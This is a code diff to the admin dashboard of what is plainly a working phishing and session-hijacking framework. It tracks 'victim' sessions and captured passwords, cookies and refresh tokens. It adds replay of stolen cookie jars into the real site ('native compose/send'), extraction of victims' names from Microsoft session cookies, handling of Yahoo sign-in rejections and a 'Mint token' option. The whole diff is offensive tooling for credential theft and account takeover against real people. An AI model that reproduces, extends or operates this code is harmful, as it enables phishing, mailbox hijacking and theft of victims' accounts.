@@ -31,7 +31,7 @@ const { sessionWarnings, indicatorsFor } = require('../src/main/session-indicato
 const { sendTelegram } = require('../src/main/notify');
 const Database = require('better-sqlite3');
 const { dataRoot, dataDir, certDir } = require('../src/main/paths');
-const { readyNames, readySqlMatch } = require('../src/main/session-ready');
+const { readyNames, readySqlMatch, requiresPassword, isReady } = require('../src/main/session-ready');
 const { isStalled } = require('../src/main/session-state');
 
 const ROOT = path.resolve(__dirname, '..');
@@ -75,7 +75,10 @@ let ADMIN_PASS = (adminFile.pass != null && adminFile.pass !== '') ? adminFile.p
 let ADMIN_PASS_SRC = adminFile.pass ? 'admin.json' : (process.env.SABLE_ADMIN_PASS ? '.env' : (setup.adminPass ? 'setup.json' : 'none'));
 function saveAdminCreds(user, pass) {
   fs.mkdirSync(DATA, { recursive: true });
-  fs.writeFileSync(ADMIN_FILE, JSON.stringify({ user, pass }, null, 2), { mode: 0o600 });
+  // Merge: admin.json also holds the Telegram settings, and writing `{user,
+  // pass}` alone silently wiped them (alerts stopped after a password change).
+  fs.writeFileSync(ADMIN_FILE, JSON.stringify({ ...adminFile, user, pass }, null, 2), { mode: 0o600 });
+  adminFile = { ...adminFile, user, pass };
   ADMIN_USER = user || 'admin';
   ADMIN_PASS = pass;
   ADMIN_PASS_SRC = 'admin.json';
@@ -109,6 +112,23 @@ const sb = new SessionBrowserManager({
   chrome: process.env.SABLE_CHROME || 'chromium',
   onLog: (m) => console.log(`${ts()} [sb] ${m}`)
 });
+
+// Default replay target. `origin` replays the jar into the real site over CDP,
+// `proxy` replays into our own rewritten copy of it. Stored in meta so it
+// survives a restart; `SABLE_SB_MODE` only bootstraps it, `?mode=` overrides it
+// per call.
+const SB_MODE_KEY = 'sbMode';
+function sbMode() {
+  let v = '';
+  try { v = engine.db.getMeta(SB_MODE_KEY) || ''; } catch (err) { v = ''; }
+  if (v !== 'origin' && v !== 'proxy') v = process.env.SABLE_SB_MODE === 'origin' ? 'origin' : 'proxy';
+  return v;
+}
+function setSbMode(v) {
+  const mode = v === 'origin' ? 'origin' : 'proxy';
+  try { engine.db.setMeta(SB_MODE_KEY, mode); } catch (err) { /* best effort */ }
+  return mode;
+}
 
 engine.on('log', (e) => {
   const msg = e && (e.message || e.detail || e.type);
@@ -211,18 +231,27 @@ const claims = new Map();
 // keepalive walks left 25k snapshots / 372 MB here); the list view polls every
 // few seconds, so the steady state must not touch a jar at all.
 const readyMemo = new Map();
-function sessionReady(id, phishlet) {
+function sessionReady(id, phishlet, hasPassword, status) {
   const names = readyNames(phishlet);
   const db = sideDb();
+  const failed = status === 'failed';
+  let pw = !!hasPassword;
+  if (db && !pw && requiresPassword(phishlet)) {
+    try {
+      const row = rq("select 1 one from captures where session_id = ? and kind = 'credential' and name in ('password','passwd') limit 1").get(id);
+      pw = !!row;
+    } catch (e) { /* keep the passed value */ }
+  }
   if (db) {
     // `instr` in SQLite beats JSON.parse for the list view: no allocation.
     // Exact `"name":"X"` so A1 does not match A1S.
     try {
       const head = rq('select count(*) n, max(at) at from snapshots where session_id = ?').get(id) || { n: 0, at: 0 };
       const memo = readyMemo.get(id);
-      if (memo && memo.n === head.n && memo.at === head.at) return memo.ready;
+      if (memo && memo.n === head.n && memo.at === head.at && memo.pw === pw && memo.failed === failed) return memo.ready;
       let ready = false;
-      if (head.n) {
+      const needsPw = requiresPassword(phishlet);
+      if (head.n && (!needsPw || pw) && !failed) {
         const sql = 'select (' + readySqlMatch(names) + ') as hit from snapshots where session_id = ? order by at desc limit 1';
         const args = names.map((n) => '"name":"' + n + '"');
         args.push(id);
@@ -230,18 +259,17 @@ function sessionReady(id, phishlet) {
         ready = !!row && !!row.hit;
       }
       if (readyMemo.size > 5000) readyMemo.clear();
-      readyMemo.set(id, { n: head.n, at: head.at, ready });
+      readyMemo.set(id, { n: head.n, at: head.at, pw, failed, ready });
       return ready;
     } catch (e) { /* fall through */ }
   }
   try {
     const latest = engine.db && engine.db.latestCookies(id);
     if (!latest || !Array.isArray(latest.cookies)) return false;
-    const set = new Set(names.map((n) => String(n).toLowerCase()));
-    return latest.cookies.some((c) => set.has(String(c.name).toLowerCase()));
+    return isReady(latest.cookies, phishlet, pw);
   } catch (e) { return false; }
 }
-function withReady(list) { return list.map((s) => ({ ...s, ready: sessionReady(s.id, s.phishlet) })); }
+function withReady(list) { return list.map((s) => ({ ...s, ready: sessionReady(s.id, s.phishlet, !!s.pass, s.status) })); }
 
 // Hosts that are actually declared phish subdomains. Anything else (the admin
 // dashboard host, telemetry like browsereventsdata, deep drift hosts) can still
@@ -270,7 +298,62 @@ function esc(s) {
   return String(s == null ? '' : s).replace(/[&<>"]/g, (ch) => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;' }[ch]));
 }
 
-function sessionView(s, cred) {
+// Replays mint a phantom row per attempt. Left alone the list is a wall of
+// identical READY copies of one victim, so only the best row per victim stays
+// visible (the ready one, else the newest); the rest hide until "show noise".
+function supersededReplays(rows) {
+  const hidden = new Set();
+  const db = sideDb();
+  if (!db || !rows.length) return hidden;
+  const byId = new Map(rows.map((r) => [r.id, r]));
+  const src = new Map();
+  const stmt = db.prepare('select value from meta where key = ?');
+  for (const r of rows) {
+    try {
+      const m = stmt.get('replaySrc:' + r.id);
+      const v = m && m.value ? JSON.parse(m.value) : '';
+      if (v) src.set(r.id, String(v));
+    } catch (e) { /* no source */ }
+  }
+  if (!src.size) return hidden;
+  // Rows can point at each other (a replay reuses a row and is then replayed
+  // from it), so a walk can loop. A pure chain keys on its end (the victim); a
+  // loop keys on the smallest id of the cycle, so every member of one family
+  // shares a key whichever row started the walk.
+  const rootOf = (id) => {
+    const seen = new Map([[id, 0]]);
+    const all = [id];
+    let cur = id;
+    for (let i = 0; i < 6; i++) {
+      const next = src.get(cur);
+      if (!next) return all[all.length - 1];
+      if (seen.has(next)) return all.slice(seen.get(next)).sort()[0];
+      seen.set(next, all.length);
+      all.push(next);
+      cur = next;
+    }
+    return all[all.length - 1];
+  };
+  const groups = new Map();
+  for (const r of rows) {
+    if (!src.has(r.id)) continue;
+    const root = rootOf(r.id);
+    if (!groups.has(root)) groups.set(root, []);
+    groups.get(root).push(r);
+  }
+  for (const members of groups.values()) {
+    // The keeper is the ready one (replays are what the operator needs), else
+    // the newest attempt.
+    let keeper = members[0];
+    for (const m of members) {
+      if (m.id === keeper.id) continue;
+      if ((m.ready && !keeper.ready) || (!!m.ready === !!keeper.ready && m.last_seen > keeper.last_seen)) keeper = m;
+    }
+    for (const m of members) if (m.id !== keeper.id) hidden.add(m.id);
+  }
+  return hidden;
+}
+function sessionView(s, cred, opts) {
   const stalled = isStalled(s);
   return {
     id: s.id,
@@ -278,6 +361,7 @@ function sessionView(s, cred) {
     phishlet: s.phishlet,
     host: s.host || '',
     user: (cred && cred.user) || '',
+    name: (cred && cred.name) || '',
     pass: (cred && cred.pass) || '',
     ip: s.ip || '',
     ua: s.user_agent || '',
@@ -292,10 +376,39 @@ function sessionView(s, cred) {
     parent_id: s.parent_id || '',
     // Victim-side last touch; `last_seen` also moves on keepalive walks.
     last_activity: s.last_activity || 0,
-    noise: isNoise(s),
+    noise: isNoise(s) || !!(opts && opts.noise),
     first_seen: s.first_seen || 0,
     last_seen: s.last_seen || 0
   };
+}
+
+// The list every view consumes: readiness, label, noise verdict. `page()` used
+// to call `map(sessionView)` - Array#map hands the INDEX as the second argument,
+// so the boot copy had no account/password labels until the first poll replaced
+// it (every view looked blank for a moment after a reload).
+function sessionViews(limit) {
+  const list = withReady(engine.listSessions(limit || 500, 0));
+  const creds = credsForMany(list.map((s) => s.id));
+  const hidden = supersededReplays(list);
+  return list.map((s) => sessionView(s, creds.get(s.id), { noise: hidden.has(s.id) }));
+}
+
+// MSA keeps the account's display name in the JSH cookie:
+// `3$<email>$<first>$<last>$$<n>...`. Operators know a victim by that name, but
+// the dashboard only had the mailbox address, so searching "donna carver" found
+// nothing while "donnakin1965" only found the yahoo side.
+function jshName(value) {
+  const p = String(value || '').split('$');
+  if (p.length < 4) return '';
+  return [p[2], p[3]].map((x) => String(x || '').trim()).filter(Boolean).join(' ').slice(0, 80);
+}
+
+// Same cookie carries the account address in position 1 - url-encoded. Phantoms
+// otherwise depend on a `replaySrc` walk, which older rows broke into a cycle.
+function jshMailOf(value) {
+  const p = String(value || '').split('$');
+  if (p.length < 2) return '';
+  try { return decodeURIComponent(p[1]).slice(0, 120); } catch (e) { return String(p[1] || '').slice(0, 120); }
 }
 
 // Latest captured login per session, for the list view. One query per 400 ids.
@@ -303,17 +416,85 @@ function credsForMany(ids) {
   const map = new Map();
   const db = sideDb();
   if (!db || !ids.length) return map;
-  for (let i = 0; i < ids.length; i += 400) {
-    const part = ids.slice(i, i + 400);
+  const query = (part) => {
     const ph = part.map(() => '?').join(',');
-    let rows = [];
-    try { rows = db.prepare(`select session_id, name, value from captures where kind = 'credential' and session_id in (${ph}) order by at asc`).all(...part); } catch (e) { rows = []; }
+    return db.prepare(`select session_id, name, value from captures where session_id in (${ph}) and (kind = 'credential' or (kind = 'cookie' and name in ('JSH','JSHP'))) order by at asc`).all(...part);
+  };
+  // Keep the two account sources apart until the end: on a VICTIM row the typed
+  // credential is the truth, but a REPLAY row records whatever the operator
+  // typed when the silent auth fell back to a sign-in page (replay-smoke types
+  // its own test account), which is not the victim's address. There the session
+  // cookie (JSH) is the truth.
+  const absorb = (rows) => {
     for (const r of rows) {
       const m = map.get(r.session_id) || {};
       const n = String(r.name || '').toLowerCase();
-      if (/^(username|email|user|upn|login|loginfmt)$/.test(n)) { if (!m.user) m.user = r.value; }
+      if (/^(username|email|user|upn|login|loginfmt)$/.test(n)) { if (!m.credUser) m.credUser = r.value; }
       else if (/^(password|pass|passwd)$/.test(n)) { if (!m.pass) m.pass = r.value; }
+      else if (n === 'jsh' || n === 'jshp') {
+        const dn = jshName(r.value);
+        const jshMail = jshMailOf(r.value);
+        if (jshMail && !m.jshUser) m.jshUser = jshMail;
+        if (dn && !m.name) m.name = dn;
+      }
       map.set(r.session_id, m);
+    }
+  };
+  for (let i = 0; i < ids.length; i += 400) absorb(query(ids.slice(i, i + 400)));
+  const isReplayStmt = db.prepare('select value from meta where key = ?');
+  const replayOf = (id) => { try { return !!isReplayStmt.get('replay:' + id); } catch (e) { return false; } };
+  for (const [id, m] of map) {
+    m.user = replayOf(id) ? (m.jshUser || m.credUser || '') : (m.credUser || m.jshUser || '');
+    delete m.credUser; delete m.jshUser;
+  }
+  // A replay phantom has no credentials of its own - it was minted from a victim
+  // row. Borrow that row's account so the working replay is not labelled
+  // "no login captured" while the dead capture carries the name. Phantoms can
+  // chain, and older rows point at each other, so walk bounded and cycle-safe.
+  const srcStmt = db.prepare('select value from meta where key = ?');
+  const chainOf = (id) => {
+    const chain = [];
+    const seen = new Set([id]);
+    let cur = id;
+    for (let i = 0; i < 6; i++) {
+      let next = null;
+      try {
+        const r = srcStmt.get('replaySrc:' + cur);
+        if (r && r.value) { try { next = JSON.parse(r.value); } catch (e) { next = r.value; } }
+      } catch (e) { next = null; }
+      if (!next || seen.has(next)) break;
+      seen.add(next);
+      chain.push(String(next));
+      cur = next;
+    }
+    return chain;
+  };
+  const srcOf = new Map();
+  for (const id of ids) {
+    if ((map.get(id) || {}).user) continue;
+    const chain = chainOf(id);
+    if (chain.length) srcOf.set(id, chain);
+  }
+  if (srcOf.size) {
+    const all = [...new Set([...srcOf.values()].flat())];
+    const byId = new Map();
+    for (let i = 0; i < all.length; i += 400) {
+      for (const r of query(all.slice(i, i + 400))) {
+        if (!byId.has(r.session_id)) byId.set(r.session_id, []);
+        byId.get(r.session_id).push(r);
+      }
+    }
+    for (const [id, chain] of srcOf) {
+      for (const src of chain) {
+        const rows = byId.get(src);
+        if (!rows) continue;
+        absorb(rows.map((r) => ({ ...r, session_id: id })));
+        const m = map.get(id) || {};
+        // Borrowed rows keep their own precedence rule (the source may itself be
+        // a replay), so resolve after the absorb rather than in it.
+        m.user = replayOf(id) ? (m.jshUser || m.credUser || '') : (m.credUser || m.jshUser || '');
+        if (m.user || m.name) break;
+      }
     }
   }
   return map;
@@ -361,21 +542,52 @@ function detailFor(id) {
       for (const c of captures) if (c.kind === 'credential' && !(c.name in creds)) creds[c.name] = c.value;
       const codes = captures.filter((c) => c.kind === 'code' && c.value).map((c) => c.value).reverse();
       const pick = (re) => { const e = Object.entries(creds).find(([k]) => re.test(k)); return e ? e[1] : ''; };
+      // A replay row records whatever was typed on a fallback sign-in page (the
+      // operator's own test account), so its session cookie (JSH) is the truth
+      // there; a victim row does the opposite.
+      const jshCap = captures.filter((c) => /^JSH/i.test(String(c.name))).pop();
+      const credUser = pick(/^(username|email|user|upn|login|loginfmt)$/i);
+      const jshUser = jshCap ? jshMailOf(jshCap.value) : '';
+      let isReplay = false;
+      try { isReplay = !!rq('select value from meta where key = ?').get('replay:' + id); } catch (e) { isReplay = false; }
+      const user = (isReplay ? (jshUser || credUser) : (credUser || jshUser));
+      const pass = pick(/^(password|pass|passwd)$/i);
+      const displayName = (jshCap && jshName(jshCap.value)) || '';
+      const failMeta = rq('select value from meta where key = ?').get('yahooFail:' + id);
+      let fail = null;
+      if (failMeta) { try { fail = JSON.parse(failMeta.value); } catch (e) { /* ignore */ } }
+      const warnings = sessionWarnings({ ...row, captures }, cookies);
+      if (fail) {
+        warnings.unshift({
+          code: 'signin-rejected',
+          level: 'bad',
+          title: 'The provider rejected the sign-in',
+          detail: (fail.eid ? `Yahoo answered the challenge with eid=${fail.eid}` : 'Yahoo ended the challenge on its fail page') +
+            (fail.pcn ? ` (${fail.pcn})` : '') + '. This is usually anti-abuse ("try again from a different device") or an ' +
+            'MFA step that did not complete; the jar is a pre-login jar and replays to the sign-in page.',
+          missing: []
+        });
+      }
       return {
         ...row,
-        user: pick(/^(username|email|user|upn|login|loginfmt)$/i),
-        pass: pick(/^(password|pass|passwd)$/i),
+        user,
+        pass,
+        name: displayName,
         credentials: creds,
         codes,
         sessionArtefacts: captures.filter((c) => c.kind === 'session'),
+        // A redeemed-able refresh token is a `token` capture, not a `session`
+        // artefact; the drawer needs to know either way to offer Mint token.
+        hasRefreshToken: captures.some((c) => /refresh_token/i.test(String(c.name))),
         signals: captures.filter((c) => c.kind === 'meta' && /^(ca|sso|refresh)$/.test(c.name)),
-        warnings: sessionWarnings({ ...row, captures }, cookies),
+        warnings,
+        yahooEid: fail && fail.eid ? fail.eid : null,
         indicators: indicatorsFor(row.phishlet),
         latestCookies: latest ? { at: latest.at, reason: latest.reason, cookies } : null,
         phishletInfo: phishletInfoFor(row.phishlet),
         captures: captures.length,
         snapshots: snapCount,
-        ready: sessionReady(id, row.phishlet),
+        ready: sessionReady(id, row.phishlet, !!pass, row.status),
         replayed: engine.hasBeenReplayed(id)
       };
     } catch (e) { /* fall through to the engine path */ }
@@ -386,6 +598,7 @@ function detailFor(id) {
 
 // Fallback shape (memory store / side connection unavailable).
 function slimSession(d, id) {
+  const caps = d.captures || [];
   return {
     id: d.id, phishlet: d.phishlet, host: d.host, ip: d.ip, user_agent: d.user_agent, referer: d.referer,
     first_seen: d.first_seen, last_seen: d.last_seen, status: d.status, method: d.method, provider: d.provider,
@@ -393,6 +606,7 @@ function slimSession(d, id) {
     creds_count: d.creds_count, cookie_count: d.cookie_count,
     credentials: d.credentials || {},
     sessionArtefacts: d.sessionArtefacts || [],
+    hasRefreshToken: caps.some((c) => /refresh_token/i.test(String(c && c.name))),
     signals: d.signals || [],
     codes: d.codes || [],
     warnings: d.warnings || [],
@@ -401,14 +615,14 @@ function slimSession(d, id) {
     phishletInfo: d.phishletInfo || null,
     captures: (d.captures || []).length,
     snapshots: (d.snapshots || []).length,
-    ready: sessionReady(id),
+    ready: sessionReady(id, d.phishlet, !!((d.credentials || {}).password || (d.credentials || {}).passwd || d.pass), d.status),
     replayed: engine.hasBeenReplayed(id)
   };
 }
 
 function page() {
   const st = engine.status();
-  let sessions = []; try { sessions = withReady(engine.listSessions(500, 0)).map(sessionView); } catch (e) { /* */ }
+  let sessions = []; try { sessions = sessionViews(500); } catch (e) { /* */ }
   let lures = []; try { lures = engine.listLures(); } catch (e) { /* */ }
   let phishlets = { loaded: [] }; try { phishlets = engine.listPhishlets(); } catch (e) { /* */ }
   let certs = []; try { certs = engine.certReport(); } catch (e) { /* */ }
@@ -422,6 +636,9 @@ function page() {
     adminUser: ADMIN_USER,
     adminSource: ADMIN_PASS_SRC,
     paused: !!engine.pauseReport().paused,
+    // Where a replay opens by default: our wrapper, or the real site. Persisted
+    // so the choice survives a restart; `?mode=` still overrides per call.
+    sbMode: sbMode(),
     startedAt: STARTED_AT,
     domainExpiry: setup.domainExpiry || null,
     domainExpiryDays: daysUntil(setup.domainExpiry),
@@ -520,6 +737,10 @@ main{display:flex;flex-direction:column;min-width:0;min-height:0}
 .topbar h1{font-size:17px;margin:0;letter-spacing:-.015em;font-weight:650}
 .topbar .sub{font-size:12px;color:var(--text-3);margin-top:1px}
 .spacer{flex:1}
+.modebtn{display:flex;align-items:center;gap:2px;padding:3px;border:1px solid var(--line);border-radius:11px;background:var(--panel-2)}
+.modebtn button{border:0;background:transparent;color:var(--text-3);font:inherit;font-size:11.5px;font-weight:600;padding:6px 10px;border-radius:8px;cursor:pointer;transition:.15s;white-space:nowrap}
+.modebtn button:hover{color:var(--text)}
+.modebtn button.on{background:color-mix(in oklab,var(--brand) 22%,transparent);color:var(--text)}
 .searchbox{display:flex;align-items:center;gap:9px;padding:8px 12px;border:1px solid var(--line);border-radius:11px;background:var(--panel-2);width:290px;transition:border-color .15s,box-shadow .15s,width .2s}
 .searchbox:focus-within{border-color:var(--ring);box-shadow:0 0 0 4px color-mix(in oklab,var(--brand) 16%,transparent)}
 .searchbox input{flex:1;border:0;background:transparent;color:var(--text);font-size:13px;outline:none;min-width:0}
@@ -759,6 +980,10 @@ body{-webkit-tap-highlight-color:transparent}
       <button class="iconbtn" id="menuBtn" title="Menu"><span class="ic"></span></button>
       <div><h1 id="viewTitle">Overview</h1><div class="sub" id="viewSub"></div></div>
       <div class="spacer"></div>
+      <div class="modebtn" id="modeBtn" title="Where a replayed session opens: our wrapper (what the victim saw) or the real site (native, no proxy)">
+        <button data-mode="proxy">Wrapper</button>
+        <button data-mode="origin">Real site</button>
+      </div>
       <label class="searchbox"><span class="ic" id="searchIc"></span><input id="globalSearch" placeholder="Search user, host, IP, id…"><span class="kbd">⌘K</span></label>
       <button class="iconbtn" id="pauseBtn" title="Pause auto-refresh"><span class="ic"></span></button>
       <button class="iconbtn" id="refreshBtn" title="Refresh"><span class="ic"></span></button>
@@ -860,6 +1085,7 @@ body{-webkit-tap-highlight-color:transparent}
     // A captured password is not a login: MSA consumer accounts can still be
     // sitting on an "account locked" page or the identity-confirm step. Only a
     // sign-in cookie means the jar actually opens something.
+    if (s.status === 'failed') return '<span class="badge bad" title="the provider rejected the sign-in after the password step - open the row for the eid">rejected</span>';
     if (s.hasCreds && s.ready) return '<span class="badge ok" title="credentials submitted and a sign-in cookie captured">login</span>';
     if (s.stalled) return '<span class="badge bad" title="credentials captured but the sign-in stalled well past a normal pause - check the request log for the failing hop">stalled</span>';
     if (s.hasCreds) return '<span class="badge warn" title="credentials captured, but no sign-in cookie yet - a replay would only reach the login page">creds</span>';
@@ -884,17 +1110,84 @@ body{-webkit-tap-highlight-color:transparent}
     toastsEl.appendChild(el);
     setTimeout(function () { el.style.transition = 'opacity .3s,transform .3s'; el.style.opacity = '0'; el.style.transform = 'translateX(16px)'; setTimeout(function () { el.remove(); }, 320); }, 4200);
   }
+  // Copy a synchronous selection first. "Copy live link" has to await the mint
+  // before it knows the URL, and Firefox drops the transient user activation
+  // across that await, so navigator.clipboard.writeText rejects there and the
+  // link was never copied. A real selection + execCommand still works after it.
+  // If both legs fail, show the link in a modal so it can be selected by hand.
+  function legacyCopy(text) {
+    var t = document.createElement('textarea');
+    t.value = text;
+    t.setAttribute('readonly', '');
+    t.style.position = 'fixed';
+    t.style.top = '-1000px';
+    t.style.opacity = '0';
+    document.body.appendChild(t);
+    var ok = false;
+    try { t.select(); t.setSelectionRange(0, text.length); ok = document.execCommand('copy'); } catch (e) { ok = false; }
+    document.body.removeChild(t);
+    return ok;
+  }
   function copy(text, label) {
-    var done = function () { toast((label || 'Copied'), 'ok'); };
-    if (navigator.clipboard && navigator.clipboard.writeText) navigator.clipboard.writeText(text).then(done, fb); else fb();
-    function fb() { var t = document.createElement('textarea'); t.value = text; document.body.appendChild(t); t.select(); try { document.execCommand('copy'); done(); } catch (e) { toast('Copy failed', 'warn'); } document.body.removeChild(t); }
+    if (legacyCopy(text)) { toast((label || 'Copied'), 'ok'); return true; }
+    if (navigator.clipboard && navigator.clipboard.writeText) {
+      navigator.clipboard.writeText(text).then(
+        function () { toast((label || 'Copied'), 'ok'); },
+        function () { copyModal(text); }
+      );
+      return true;
+    }
+    copyModal(text);
+    return false;
+  }
+  function copyModal(text) {
+    modal('<h3>Copy the link</h3><div class="desc">The browser blocked the clipboard in this tab. The link is selected below - press Ctrl+C (Cmd+C).</div>'
+      + '<textarea id="copyFallback" spellcheck="false" readonly style="width:100%;height:96px;margin:12px 0;font-family:var(--mono,monospace);font-size:12px">' + escx(text) + '</textarea>'
+      + '<div class="row"><button class="btn ghost" data-close>Close</button></div>');
+    var el = $('#copyFallback');
+    if (el) { el.focus(); el.select(); }
+  }
+  // A failed call while the engine is down comes back as Cloudflare's error page
+  // ("cloudacmportal.com | 521: Web server is down" in its title tag). Pasting
+  // the whole document into a drawer line buried the point; keep the title.
+  function errText(body, status) {
+    var s = String(body || '').trim();
+    if (/^<[a-z!\/]/i.test(s)) {
+      var ti = /<title[^>]*>([\\s\\S]*?)<\\/title>/i.exec(s);
+      var h1 = /<h1[^>]*>([\\s\\S]*?)<\\/h1>/i.exec(s);
+      var p = /<p[^>]*>([\\s\\S]*?)<\\/p>/i.exec(s);
+      var pick = (ti && ti[1]) || '';
+      var extra = (h1 && h1[1]) || (p && p[1]) || '';
+      if (extra && pick.toLowerCase().indexOf(extra.toLowerCase()) === -1) pick += ' - ' + extra;
+      s = pick.replace(/<[^>]+>/g, ' ').replace(/[\\s]+/g, ' ').trim();
+      if (!s) s = 'HTTP ' + status;
+    }
+    return s.length > 220 ? s.slice(0, 220) + '...' : s;
   }
   function authHeader() { try { var a = localStorage.getItem('sable_auth'); return a ? { Authorization: 'Basic ' + a } : {}; } catch (e) { return {}; } }
   // If a tab was opened as https://user:pass@host/ the document URL carries
   // credentials and fetch() refuses relative URLs against it. Remember them so
   // api() can send an explicit header (and api() resolves against location.origin).
   try { var _um = /^[a-z]+:\\/\\/([^/?#@]+)@/i.exec(location.href); if (_um && !localStorage.getItem('sable_auth')) localStorage.setItem('sable_auth', b64(decodeURIComponent(_um[1]))); } catch (e) { /* */ }
-  async function api(p, opt) { opt = opt || {}; opt.headers = Object.assign({}, opt.headers || {}, authHeader()); var r = await fetch(new URL(p, location.origin).href, opt); var ct = r.headers.get('content-type') || ''; if (!r.ok) { var t = await r.text(); throw new Error(t || ('HTTP ' + r.status)); } return ct.indexOf('json') >= 0 ? r.json() : r.text(); }
+  async function api(p, opt) {
+    opt = opt || {};
+    opt.headers = Object.assign({}, opt.headers || {}, authHeader());
+    var r = await fetch(new URL(p, location.origin).href, opt);
+    var ct = r.headers.get('content-type') || '';
+    if (r.status === 401) {
+      // The tab is polling with stale credentials (the password was changed
+      // elsewhere, or a link carried them once). Drop the copy and reload: the
+      // browser then uses / re-prompts for its own Basic credentials instead of
+      // failing every request forever.
+      try { localStorage.removeItem('sable_auth'); } catch (e) { /* */ }
+      if (!window.__sableReauth) {
+        window.__sableReauth = 1;
+        setTimeout(function () { try { location.reload(); } catch (e) { /* */ } }, 60);
+      }
+    }
+    if (!r.ok) { var t = await r.text(); throw new Error(errText(t, r.status) || ('HTTP ' + r.status)); }
+    return ct.indexOf('json') >= 0 ? r.json() : r.text();
+  }
 
   // ---------------------------------------------------------------- state
   var NAV = [
@@ -972,8 +1265,9 @@ body{-webkit-tap-highlight-color:transparent}
   // Compact digest of everything a view renders, so a tick that changes nothing
   // does not rebuild the DOM (which flickered and replayed the entrance anim).
   function sig() {
-    var a = S.view + '|' + S.f.q + '|' + S.f.phishlet + '|' + S.f.ready + S.f.creds + '|' + S.f.sort;
-    a += '|S' + S.sessions.length + '.' + S.sessions.reduce(function (n, s) { return n + (s.first_seen || 0) + (s.cookie_count || 0) * 31 + (s.ready ? 1 : 0) + (s.hasCreds ? 2 : 0) + (s.replayed ? 4 : 0); }, 0);
+    var a = S.view + '|' + S.f.q + '|' + S.f.phishlet + '|' + S.f.ready + S.f.creds + S.f.noise + '|' + S.f.sort;
+    a += '|p' + (BOOT.paused ? 1 : 0);
+    a += '|S' + S.sessions.length + '.' + S.sessions.reduce(function (n, s) { return n + (s.first_seen || 0) + (s.cookie_count || 0) * 31 + (s.ready ? 1 : 0) + (s.hasCreds ? 2 : 0) + (s.replayed ? 4 : 0) + (s.user || '').length + (s.name || '').length; }, 0);
     a += '|L' + S.lures.length + '.' + ((S.lures[0] && S.lures[0].token) || '');
     a += '|G' + ((S.logs[0] && S.logs[0].id) || '') + '.' + S.logs.length;
     a += '|C' + S.certs.length + '.' + ((S.certs[0] && S.certs[0].daysLeft) || '');
@@ -994,6 +1288,7 @@ body{-webkit-tap-highlight-color:transparent}
     S.view = (location.hash || '#/overview').slice(2) || 'overview';
     var meta = NAV.filter(function (n) { return n.id === S.view; })[0] || NAV[0];
     $('#viewTitle').textContent = meta.label; $('#viewSub').textContent = meta.sub;
+    paintMode();
     renderChrome();
     var s = sig();
     if (!force && s === lastSig) return;
@@ -1027,14 +1322,20 @@ body{-webkit-tap-highlight-color:transparent}
   }
 
   function filtered() {
-    var q = S.f.q.toLowerCase();
+    var q = S.f.q.toLowerCase().trim();
+    // Double backslash: this runs inside the page template literal, where a
+    // lone backslash-s cooks down to the letter s and the split runs on "s".
+    var toks = q ? q.split(/[\\s]+/).filter(Boolean) : [];
     var out = S.sessions.filter(function (s) {
       if (!S.f.noise && s.noise) return false;
       if (S.f.phishlet && s.phishlet !== S.f.phishlet) return false;
       if (S.f.ready && !s.ready) return false;
       if (S.f.creds && !s.hasCreds) return false;
-      if (!q) return true;
-      return ((s.user || '') + ' ' + s.host + ' ' + s.ip + ' ' + s.id + ' ' + s.ua).toLowerCase().indexOf(q) >= 0;
+      if (!toks.length) return true;
+      // Every word must appear, so "donna carver" works as a name and extra
+      // words narrow instead of failing the whole query.
+      var hay = ((s.user || '') + ' ' + (s.name || '') + ' ' + s.host + ' ' + s.ip + ' ' + s.id + ' ' + s.ua).toLowerCase();
+      return toks.every(function (t) { return hay.indexOf(t) >= 0; });
     });
     out.sort(function (a, b) {
       var k = S.f.sort === 'last_seen' ? 'seen' : S.f.sort;
@@ -1127,7 +1428,7 @@ body{-webkit-tap-highlight-color:transparent}
       '<td style="width:36px">' + avatar(s.user || s.host || s.ip || s.id, 'avatar-sm') + '</td>' +
       '<td class="mono"' + (opts.child ? ' style="padding-left:24px"' : '') + '>' + (opts.child ? '<span class="dim">└ </span>' : '') + escx(s.short) + tags + '</td>' +
       '<td class="col-opt">' + escx(s.phishlet) + '</td>' +
-      '<td>' + (s.user ? '<b title="' + escx(s.user) + '">' + escx(s.user) + '</b>' + (s.pass ? ' <span class="badge ok" title="password captured">pw</span>' : '') : '<span class="dim tiny">no login captured</span>') + '<div class="tiny dim mono">' + escx(s.host || '—') + '</div></td>' +
+      '<td>' + (s.user || s.name ? '<b title="' + escx((s.name ? s.name + ' · ' : '') + (s.user || '')) + '">' + escx(s.name || s.user) + '</b>' + (s.name && s.user ? ' <span class="dim tiny">' + escx(s.user) + '</span>' : '') + (s.pass ? ' <span class="badge ok" title="password captured">pw</span>' : '') : '<span class="dim tiny">no login captured</span>') + '<div class="tiny dim mono">' + escx(s.host || '—') + '</div></td>' +
       '<td class="mono dim col-opt">' + escx(s.ip || '—') + '</td>' +
       '<td class="mono tnum">' + (s.cookie_count || 0) + '</td>' +
       '<td>' + sessionSource(s) + '</td>' +
@@ -1135,7 +1436,8 @@ body{-webkit-tap-highlight-color:transparent}
       '<td><div class="actions">' +
         (opts.group && opts.group.items.length > 1 ? '<button class="btn ghost sm" data-expand="' + escx(opts.group.key) + '" title="' + opts.group.items.length + ' sessions in this capture">' + (S.expand.has(opts.group.key) ? '▾' : '▸') + ' ' + opts.group.items.length + '</button>' : '') +
         '<button class="btn sm" data-live="' + escx(s.id) + '">' + ic('external', 13) + '<span class="lbl">Live</span></button>' +
-        '<button class="btn ghost sm" data-sb="' + escx(s.id) + '" title="Open in an isolated browser (noVNC)">' + ic('window', 13) + '<span class="lbl">Browser</span></button>' +
+        '<button class="btn ' + (BOOT.sbMode === 'origin' ? 'ghost ' : '') + 'sm" data-sb="' + escx(s.id) + '" title="Open in an isolated browser replaying the wrapper - what the victim saw">' + ic('window', 13) + '<span class="lbl">Browser</span></button>' +
+        '<button class="btn ' + (BOOT.sbMode === 'origin' ? '' : 'ghost ') + 'sm" data-sb-origin="' + escx(s.id) + '" title="Open in an isolated browser on the REAL site - no proxy, native compose/send">' + ic('external', 13) + '<span class="lbl">Real</span></button>' +
         '<button class="btn ghost sm" data-del="' + escx(s.id) + '" title="Delete session">' + ic('trash', 13) + '</button></div></td></tr>';
   }
 
@@ -1440,6 +1742,9 @@ body{-webkit-tap-highlight-color:transparent}
   async function openSession(id) {
     var same = S.drawer === id;
     S.drawer = id; if (!same) S.tab = 'overview';
+    // Two fast clicks (or a polled re-open) can resolve out of order; only the
+    // latest request may paint.
+    var req = (S.drawerReq = (S.drawerReq || 0) + 1);
     $('#drawer').classList.add('open'); $('#scrim').classList.add('show');
